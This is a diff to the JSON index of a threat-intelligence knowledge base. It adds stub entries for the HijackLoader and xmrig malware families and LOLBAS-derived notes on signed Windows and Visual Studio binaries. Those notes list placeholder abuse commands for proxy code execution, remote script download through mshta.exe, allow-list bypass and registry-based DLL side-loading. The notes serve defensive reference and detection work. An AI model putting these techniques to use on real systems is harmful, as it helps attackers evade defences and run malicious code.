@@ -29060,6 +29060,30 @@
    "backlinks": []
   },
   {
+   "id": "hijackloader",
+   "title": "HijackLoader",
+   "type": "family",
+   "tags": [
+    "auto",
+    "Electron",
+    "Github",
+    "HijackLoader",
+    "WIN",
+    "delivery",
+    "exe"
+   ],
+   "aliases": [],
+   "severity": null,
+   "status": "stub",
+   "source": null,
+   "path": "notes/families/auto/hijackloader.md",
+   "links": [
+    "malware-families"
+   ],
+   "body": "# HijackLoader\n\n> Auto-created by the intel pipeline: seen 71 times in abuse.ch feeds (first 2026-12-04, last 2026-12-06). Research it and replace this stub.\n\nRelated: [[malware-families]]",
+   "backlinks": []
+  },
+  {
    "id": "iclickfix",
    "title": "IClickFix",
    "type": "family",
@@ -29843,6 +29867,30 @@
    "backlinks": []
   },
   {
+   "id": "xmrig",
+   "title": "xmrig",
+   "type": "family",
+   "tags": [
+    "auto",
+    "CoinMiner",
+    "MoneroMiner",
+    "c2",
+    "exe",
+    "op-2026-020",
+    "pages-dev"
+   ],
+   "aliases": [],
+   "severity": null,
+   "status": "stub",
+   "source": null,
+   "path": "notes/families/auto/xmrig.md",
+   "links": [
+    "malware-families"
+   ],
+   "body": "# xmrig\n\n> Auto-created by the intel pipeline: seen 61 times in abuse.ch feeds (first 2026-12-04, last 2026-12-06). Research it and replace this stub.\n\nRelated: [[malware-families]]",
+   "backlinks": []
+  },
+  {
    "id": "discord-token-grabber",
    "title": "Discord token grabber",
    "type": "family",
@@ -30240,6 +30288,7 @@
     "guloader",
     "hajime",
     "hermes-stealer",
+    "hijackloader",
     "iclickfix",
     "jackskid",
     "jalapeno",
@@ -30279,7 +30328,8 @@
     "vshell",
     "wannacry",
     "wannacryptor",
-    "wardenstealer"
+    "wardenstealer",
+    "xmrig"
    ]
   },
   {
@@ -30970,8 +31020,10 @@
     "manage-bde-wsf",
     "mavinject-exe",
     "mftrace-exe",
+    "microsoft-codecoverage-console-exe",
     "microsoft-nodejstools-pressanykey-exe",
     "microsoft-workflow-compiler-exe",
+    "microsoft-xsldebugger-host-exe",
     "mmc-exe",
     "mofcomp-exe",
     "mpcmdrun-exe",
@@ -31068,6 +31120,8 @@
     "teams-exe",
     "techniques",
     "testwindowremoteagent-exe",
+    "texttransform-exe",
+    "texttransformcore-exe",
     "tracker-exe",
     "ttdinject-exe",
     "tttracer-exe",
@@ -31076,6 +31130,7 @@
     "url-dll",
     "utilityfunctions-ps1",
     "vbc-exe",
+    "vcxprojreader-exe",
     "verclsid-exe",
     "visio-exe",
     "visualuiaverifynative-exe",
@@ -33480,6 +33535,26 @@
    "backlinks": []
   },
   {
+   "id": "microsoft-codecoverage-console-exe",
+   "title": "Microsoft.CodeCoverage.Console.exe (LOLBin)",
+   "type": "tool",
+   "tags": [
+    "lolbas",
+    "lolbin",
+    "execute"
+   ],
+   "aliases": [],
+   "severity": null,
+   "status": "imported",
+   "source": null,
+   "path": "notes/tools/lolbas/microsoft-codecoverage-console-exe.md",
+   "links": [
+    "lolbins"
+   ],
+   "body": "# Microsoft.CodeCoverage.Console.exe\n\nCommand-line code-coverage tool shipped with Visual Studio.\n\n## How attackers use it\n- **Execute** (T1127): Executes an arbitrary command as a child of the signed code-coverage host via `CodeCoverage.exe`, breaking the parent-process lineage that would normally point at the real launcher.\n  `Microsoft.CodeCoverage.Console.exe collect {CMD}`\n\n## Normal locations\n- `C:\\Program Files\\Microsoft Visual Studio\\18\\Community\\Common7\\IDE\\Extensions\\Microsoft\\CodeCoverage.Console\\Microsoft.CodeCoverage.Console.exe`\n- `C:\\Program Files\\Microsoft Visual Studio\\2022\\Enterprise\\Common7\\IDE\\Extensions\\Microsoft\\CodeCoverage.Console\\Microsoft.CodeCoverage.Console.exe`\n- `C:\\Program Files\\Microsoft Visual Studio\\2022\\Community\\Common7\\IDE\\Extensions\\Microsoft\\CodeCoverage.Console\\Microsoft.CodeCoverage.Console.exe`\n- `C:\\Program Files\\Microsoft Visual Studio\\2022\\Professional\\Common7\\IDE\\Extensions\\Microsoft\\CodeCoverage.Console\\Microsoft.CodeCoverage.Console.exe`\n\nRelated: [[lolbins]]\n\n_Source: LOLBAS Project (https://lolbas-project.github.io), GPL-3.0. Imported automatically._",
+   "backlinks": []
+  },
+  {
    "id": "microsoft-nodejstools-pressanykey-exe",
    "title": "Microsoft.NodejsTools.PressAnyKey.exe (LOLBin)",
    "type": "tool",
@@ -33518,6 +33593,26 @@
     "lolbins"
    ],
    "body": "# Microsoft.Workflow.Compiler.exe\n\nA utility included with .NET that is capable of compiling and executing C# or VB.net code.\n\n## How attackers use it\n- **Execute** (T1127): Compile and execute C# or VB.net code in a XOML file referenced in the first argument (any extension accepted).\n  `Microsoft.Workflow.Compiler.exe {PATH} {PATH:.log}`\n- **Execute** (T1127): Compile and execute C# or VB.net code in a XOML file referenced in the test.txt file.\n  `Microsoft.Workflow.Compiler.exe {PATH} {PATH:.log}`\n- **AWL Bypass** (T1127): Compile and execute C# or VB.net code in a XOML file referenced in the test.txt file.\n  `Microsoft.Workflow.Compiler.exe {PATH} {PATH:.log}`\n\n## Normal locations\n- `C:\\Windows\\Microsoft.Net\\Framework64\\v4.0.30319\\Microsoft.Workflow.Compiler.exe`\n\nRelated: [[lolbins]]\n\n_Source: LOLBAS Project (https://lolbas-project.github.io), GPL-3.0. Imported automatically._",
+   "backlinks": []
+  },
+  {
+   "id": "microsoft-xsldebugger-host-exe",
+   "title": "Microsoft.XslDebugger.Host.exe (LOLBin)",
+   "type": "tool",
+   "tags": [
+    "lolbas",
+    "lolbin",
+    "execute"
+   ],
+   "aliases": [],
+   "severity": null,
+   "status": "imported",
+   "source": null,
+   "path": "notes/tools/lolbas/microsoft-xsldebugger-host-exe.md",
+   "links": [
+    "lolbins"
+   ],
+   "body": "# Microsoft.XslDebugger.Host.exe\n\nXSLT Execution Utility included with Visual Studio for debugging XSLT transformations\n\n## How attackers use it\n- **Execute** (T1220): Execute C#/JScript/VBScript code through XML/XSL Transformation.\n  `Microsoft.XslDebugger.Host.exe {PATH_ABSOLUTE:.xml} {PATH_ABSOLUTE:.xsl} /enable:all`\n\n## Normal locations\n- `C:\\Program Files\\Microsoft Visual Studio\\2022\\Community\\Common7\\IDE\\Xml\\Microsoft.XslDebugger.Host.exe`\n- `C:\\Program Files (x86)\\Microsoft Visual Studio\\2022\\Community\\Common7\\IDE\\Xml\\Microsoft.XslDebugger.Host.exe`\n- `C:\\Program Files\\Microsoft Visual Studio\\2022\\Professional\\Common7\\IDE\\Xml\\Microsoft.XslDebugger.Host.exe`\n- `C:\\Program Files\\Microsoft Visual Studio\\2022\\Enterprise\\Common7\\IDE\\Xml\\Microsoft.XslDebugger.Host.exe`\n\nRelated: [[lolbins]]\n\n_Source: LOLBAS Project (https://lolbas-project.github.io), GPL-3.0. Imported automatically._",
    "backlinks": []
   },
   {
@@ -33828,7 +33923,7 @@
    "links": [
     "lolbins"
    ],
-   "body": "# Mshta.exe\n\nUsed by Windows to execute html applications. (.hta)\n\n## How attackers use it\n- **Execute** (T1218.005): Opens the target .HTA and executes embedded JavaScript, JScript, or VBScript.\n  `mshta.exe {PATH:.hta}`\n- **Execute** (T1218.005): Executes VBScript supplied as a command line argument.\n  `mshta.exe vbscript:Close(Execute(\"GetObject(\"\"script:{REMOTEURL:.sct}\"\")\"))`\n- **Execute** (T1218.005): Executes JavaScript supplied as a command line argument.\n  `mshta.exe javascript:a=GetObject(\"script:{REMOTEURL:.sct}\").Exec();close();`\n- **ADS** (T1218.005): Opens the target .HTA and executes embedded JavaScript, JScript, or VBScript.\n  `mshta.exe \"{PATH_ABSOLUTE}:file.hta\"`\n- **Download** (T1105): It will download a remote payload and place it in INetCache.\n  `mshta.exe {REMOTEURL}`\n\n## Normal locations\n- `C:\\Windows\\System32\\mshta.exe`\n- `C:\\Windows\\SysWOW64\\mshta.exe`\n\nRelated: [[lolbins]]\n\n_Source: LOLBAS Project (https://lolbas-project.github.io), GPL-3.0. Imported automatically._",
+   "body": "# Mshta.exe\n\nUsed by Windows to execute html applications. (.hta)\n\n## How attackers use it\n- **Execute** (T1218.005): Opens the target .HTA and executes embedded JavaScript, JScript, or VBScript.\n  `mshta.exe {PATH:.hta}`\n- **Execute** (T1218.005): Executes VBScript supplied as a command line argument.\n  `mshta.exe vbscript:Close(Execute(\"GetObject(\"\"script:{REMOTEURL:.sct}\"\")\"))`\n- **Execute** (T1218.005): Executes JavaScript supplied as a command line argument.\n  `mshta.exe javascript:a=GetObject(\"script:{REMOTEURL:.sct}\").Exec();close();`\n- **ADS** (T1218.005): Opens the target .HTA and executes embedded JavaScript, JScript, or VBScript.\n  `mshta.exe \"{PATH_ABSOLUTE}:file.hta\"`\n- **Download** (T1105): It will download a remote payload and place it in INetCache.\n  `mshta.exe {REMOTEURL}`\n- **Execute** (T1218.005): Reads the default value of `HKCU\\Software\\Classes\\CLSID\\{25336920-03F9-11CF-8FD0-00AA00686F13}\\InProcServer32` and passes it to LoadLibrary, loading that DLL in-process. Pointing this user-writable value at an attacker DLL side-loads it through the signed mshta.exe with an empty command line.\n  `mshta.exe`\n\n## Normal locations\n- `C:\\Windows\\System32\\mshta.exe`\n- `C:\\Windows\\SysWOW64\\mshta.exe`\n\nRelated: [[lolbins]]\n\n_Source: LOLBAS Project (https://lolbas-project.github.io), GPL-3.0. Imported automatically._",
    "backlinks": []
   },
   {
@@ -35451,6 +35546,46 @@
    "backlinks": []
   },
   {
+   "id": "texttransform-exe",
+   "title": "TextTransform.exe (LOLBin)",
+   "type": "tool",
+   "tags": [
+    "lolbas",
+    "lolbin",
+    "execute"
+   ],
+   "aliases": [],
+   "severity": null,
+   "status": "imported",
+   "source": null,
+   "path": "notes/tools/lolbas/texttransform-exe.md",
+   "links": [
+    "lolbins"
+   ],
+   "body": "# TextTransform.exe\n\nT4 Text Template transformation tool included with Visual Studio. Processes T4 template files (.tt) that can contain arbitrary C# or VB.NET code which executes during template processing. Part of the \"Text Template Transformation\" component (`Microsoft.VisualStudio.Component.TextTemplating`) in Visual Studio.\n\n## How attackers use it\n- **Execute** (T1127): Executes code contained in a T4 template file (.tt) as VB.net or C# (with full .NET Framework access).\n  `TextTransform.exe {PATH:.tt}`\n\n## Normal locations\n- `C:\\Program Files\\Microsoft Visual Studio\\2022\\Community\\Common7\\IDE\\TextTransform.exe`\n- `C:\\Program Files\\Microsoft Visual Studio\\2022\\Professional\\Common7\\IDE\\TextTransform.exe`\n- `C:\\Program Files\\Microsoft Visual Studio\\2022\\Enterprise\\Common7\\IDE\\TextTransform.exe`\n- `c:\\Program Files\\Microsoft Visual Studio\\18\\Community\\Common7\\IDE\\TextTransform.exe`\n- `c:\\Program Files\\Microsoft Visual Studio\\18\\Professional\\Common7\\IDE\\TextTransform.exe`\n- `c:\\Program Files\\Microsoft Visual Studio\\18\\Enterprise\\Common7\\IDE\\TextTransform.exe`\n\nRelated: [[lolbins]]\n\n_Source: LOLBAS Project (https://lolbas-project.github.io), GPL-3.0. Imported automatically._",
+   "backlinks": []
+  },
+  {
+   "id": "texttransformcore-exe",
+   "title": "TextTransformCore.exe (LOLBin)",
+   "type": "tool",
+   "tags": [
+    "lolbas",
+    "lolbin",
+    "execute"
+   ],
+   "aliases": [],
+   "severity": null,
+   "status": "imported",
+   "source": null,
+   "path": "notes/tools/lolbas/texttransformcore-exe.md",
+   "links": [
+    "lolbins"
+   ],
+   "body": "# TextTransformCore.exe\n\n.NET Core T4 Text Template transformation tool included with Visual Studio. Processes T4 template files (.tt) that can contain arbitrary C# code which executes during template processing. Part of the \"Text Template Transformation\" component (`Microsoft.VisualStudio.Component.TextTemplating`) in Visual Studio. Requires .NET Core Runtime to be pre-installed.\n\n## How attackers use it\n- **Execute** (T1127): Executes code contained in a T4 template file (.tt) as VB.net or C# (with full .NET Framework access).\n  `TextTransformCore.exe {PATH:.tt}`\n\n## Normal locations\n- `C:\\Program Files\\Microsoft Visual Studio\\2022\\Community\\Common7\\IDE\\TextTransformCore.exe`\n- `C:\\Program Files\\Microsoft Visual Studio\\2022\\Professional\\Common7\\IDE\\TextTransformCore.exe`\n- `C:\\Program Files\\Microsoft Visual Studio\\2022\\Enterprise\\Common7\\IDE\\TextTransformCore.exe`\n- `C:\\Program Files\\Microsoft Visual Studio\\18\\Community\\Common7\\IDE\\TextTransformCore.exe`\n- `C:\\Program Files\\Microsoft Visual Studio\\18\\Professional\\Common7\\IDE\\TextTransformCore.exe`\n- `C:\\Program Files\\Microsoft Visual Studio\\18\\Enterprise\\Common7\\IDE\\TextTransformCore.exe`\n\nRelated: [[lolbins]]\n\n_Source: LOLBAS Project (https://lolbas-project.github.io), GPL-3.0. Imported automatically._",
+   "backlinks": []
+  },
+  {
    "id": "tracker-exe",
    "title": "Tracker.exe (LOLBin)",
    "type": "tool",
@@ -35612,6 +35747,26 @@
     "lolbins"
    ],
    "body": "# vbc.exe\n\nBinary file used for compile vbs code\n\n## How attackers use it\n- **Compile** (T1127): Binary file used by .NET to compile Visual Basic code to an executable.\n  `vbc.exe /target:exe {PATH_ABSOLUTE:.vb}`\n- **Compile** (T1127): Binary file used by .NET to compile Visual Basic code to an executable.\n  `vbc -reference:Microsoft.VisualBasic.dll {PATH_ABSOLUTE:.vb}`\n\n## Normal locations\n- `C:\\Windows\\Microsoft.NET\\Framework\\v4.0.30319\\vbc.exe`\n- `C:\\Windows\\Microsoft.NET\\Framework\\v3.5\\vbc.exe`\n- `C:\\Windows\\Microsoft.NET\\Framework\\v2.0.50727\\vbc.exe`\n- `C:\\Windows\\Microsoft.NET\\Framework64\\v4.0.30319\\vbc.exe`\n- `C:\\Windows\\Microsoft.NET\\Framework64\\v3.5\\vbc.exe`\n- `C:\\Windows\\Microsoft.NET\\Framework64\\v2.0.50727\\vbc.exe`\n\nRelated: [[lolbins]]\n\n_Source: LOLBAS Project (https://lolbas-project.github.io), GPL-3.0. Imported automatically._",
+   "backlinks": []
+  },
+  {
+   "id": "vcxprojreader-exe",
+   "title": "VcxprojReader.exe (LOLBin)",
+   "type": "tool",
+   "tags": [
+    "lolbas",
+    "lolbin",
+    "execute"
+   ],
+   "aliases": [],
+   "severity": null,
+   "status": "imported",
+   "source": null,
+   "path": "notes/tools/lolbas/vcxprojreader-exe.md",
+   "links": [
+    "lolbins"
+   ],
+   "body": "# VcxprojReader.exe\n\nMicrosoft Visual Studio C++ design-time project reader used to evaluate project data and design-time build targets.\n\n## How attackers use it\n- **Execute** (T1127): Loads caller-controlled MSBuild XML and executes a redefined design-time target, such as GetProjectDirectories. CodeTaskFactory can compile and execute inline C# inside VcxprojReader.exe, while an Exec task can launch a child process. No payload DLL, signing, or host relocation is required; the input extension is not enforced and MOTW on the tested XML was ignored on this CLI path.\n  `VcxprojReader.exe /DataBase:x /WriteProjectData /WriteDynamicConfigData \"/p:Configuration=Debug;Platform=x64\" \"{PATH_ABSOLUTE:.csproj}\"`\n\n## Normal locations\n- `C:\\Program Files\\Microsoft Visual Studio\\2022\\Community\\Common7\\IDE\\VcxprojReader.exe`\n\nRelated: [[lolbins]]\n\n_Source: LOLBAS Project (https://lolbas-project.github.io), GPL-3.0. Imported automatically._",
    "backlinks": []
   },
   {
